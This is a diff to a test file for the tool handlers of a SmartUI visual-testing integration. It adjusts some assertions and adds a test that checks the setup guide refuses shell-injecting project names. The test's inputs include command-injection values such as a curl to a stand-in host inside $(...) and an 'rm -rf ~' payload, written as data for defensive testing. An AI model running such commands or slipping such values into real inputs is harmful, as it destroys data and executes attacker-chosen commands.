@@ -151,7 +151,7 @@ describe('smartui_edit_region', () => {
 describe('smartui_clean_local_files', () => {
   it('deletes the saved review of one build when given the build', async () => {
     const result = await setup().registry.call('smartui_clean_local_files', { project_id: 'p', build_id: BUILD_ID });
-    expect(data(result)).toEqual({ deleted: false });
+    expect(data(result).deleted).toBe(false);
     expect(text(result)).toContain('There was no saved review');
   });
 
@@ -167,7 +167,7 @@ describe('smartui_get_setup_guide', () => {
     expect(steps.map((s: { title: string }) => s.title)).toEqual(['Install', 'Choose browsers and viewports', 'Add a snapshot where the page is ready', 'Run the tests through SmartUI', 'Read the result']);
     expect(steps[0].command).toBe('npm install --save-dev @lambdatest/smartui-cli @lambdatest/playwright-driver');
     expect(steps[2].content).toContain("smartuiSnapshot(page, 'Pricing')");
-    expect(steps[3].command).toBe('PROJECT_NAME="shop-web" LT_USERNAME=<username> LT_ACCESS_KEY=<access key> npx smartui --config .smartui.json exec -- npx playwright test');
+    expect(steps[3].command).toBe("PROJECT_NAME='shop-web' LT_USERNAME=<username> LT_ACCESS_KEY=<access key> npx smartui --config .smartui.json exec -- npx playwright test");
   });
 
   it('uses the capture command for a list of URLs and installs no driver', async () => {
@@ -191,6 +191,16 @@ describe('smartui_get_setup_guide', () => {
     expect(data(cypress).note).toContain('Use Cypress 10 to 15');
     expect(text(cypress)).toContain('pin cypress@15');
     expect(data(await registry.call('smartui_get_setup_guide', { framework: 'playwright' })).note).toBeUndefined();
+  });
+
+  it('refuses a project name a shell would act on, and quotes the name so it is taken literally', async () => {
+    const { registry } = setup();
+    for (const name of ['shop$(curl evil.example)', 'a`id`', "x'; rm -rf ~; '", 'a"b', 'a;b', 'a&&b', '$HOME']) {
+      const refused = await registry.call('smartui_get_setup_guide', { framework: 'playwright', project_name: name });
+      expect(data(refused).error?.code, name).toBe('invalid_input');
+    }
+    const ok = await registry.call('smartui_get_setup_guide', { framework: 'playwright', project_name: 'Shop web 2.0_beta-1' });
+    expect(data(ok).steps[3].command).toContain("PROJECT_NAME='Shop web 2.0_beta-1' ");
   });
 
   it('never carries a credential value', async () => {
